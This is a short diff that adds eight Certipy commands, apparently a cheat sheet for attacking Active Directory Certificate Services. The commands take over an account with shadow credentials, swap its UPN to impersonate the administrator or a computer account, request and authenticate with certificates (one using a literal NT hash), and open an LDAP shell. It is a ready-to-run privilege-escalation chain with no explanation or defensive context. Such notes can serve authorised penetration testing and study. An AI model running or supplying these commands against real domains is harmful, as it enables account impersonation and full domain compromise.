@@ -1,0 +1,8 @@
+certipy shadow auto -username "user@domain.local" -p "password" -account admin -dc-ip 10.10.10.10
+certipy account update -username "user@domain.local" -p "password" -user admin -upn administrator -dc-ip 10.10.10.10
+certipy req -username "admin@domain.local" -hashes "hashes" -target "10.10.10.10" -ca 'DOMAIN-CA' -template 'user' -debug
+certipy account update -username "user@domain.local" -p "password" -user admin -upn admin -dc-ip 10.10.10.10
+certipy auth -pfx 'administrator.pfx' -domain "domain.local" -dc-ip 10.10.10.10
+certipy account update -username "user@domain.local" -p "password" -user admin -upn 'computer$@domain.local' -dc-ip 10.10.10.10
+certipy req -username "admin@domain.local" -hashes "3b60abbc25770511334b3829866b08f1" -target "10.10.10.10" -ca 'DOMAIN-CA' -template 'user' -debug
+certipy auth -pfx 'computer.pfx' -domain "domain.local" -dc-ip 10.10.10.10 -ldap-shell
